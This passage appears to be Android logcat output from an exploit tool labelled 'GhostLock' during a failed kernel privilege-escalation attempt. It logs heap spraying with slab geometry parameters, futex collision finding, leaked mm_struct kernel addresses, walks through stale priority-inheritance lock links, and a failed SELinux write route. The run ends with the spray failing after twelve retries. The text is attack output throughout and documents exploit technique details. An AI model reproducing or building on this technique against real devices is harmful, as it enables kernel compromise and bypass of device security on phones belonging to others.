+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +458ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1055ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 10/3 at 37%
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2198ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8038d0d000 +2281ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8038d0d000 slab_base=ffffff8038d0c000 frag_order=2
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 11/12 +27582ms
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-04 15:18:19.083  3147  3147 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +472ms
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [*] [spray] finding futex collisions... +1055ms
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [*] [spray] early collision screen 10/3 at 37%
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [*] [spray] futex collisions found +2298ms
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8046fca000 +2312ms
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [*] [spray] leaked=ffffff8046fca000 slab_base=ffffff8046fc8000 frag_order=2
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [-] slot1 owner == slot0 owner (ffffff8002bc26c0); walk 2 will follow a stale PI link -- set GHOSTLOCK_TASK_LEAK=1 or use set_route_owners()
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [-] owner pool can only offer init_task again and it was already walked this run -- REFUSING (a second walk through its stale PI links is the +0xfa8/+0x1b0 NULL-lock crash)
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [-] prepare_kernel_page retry 12/12 +30119ms
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [-]   heap spray failed
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [-] W1: SELinux attempt 3 route failed; backing off
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [-] Write 1 failed
+10-04 15:18:19.084  3147  3147 I GhostLock: PL| [bridge] runner exited rc=1 (raw status 256)
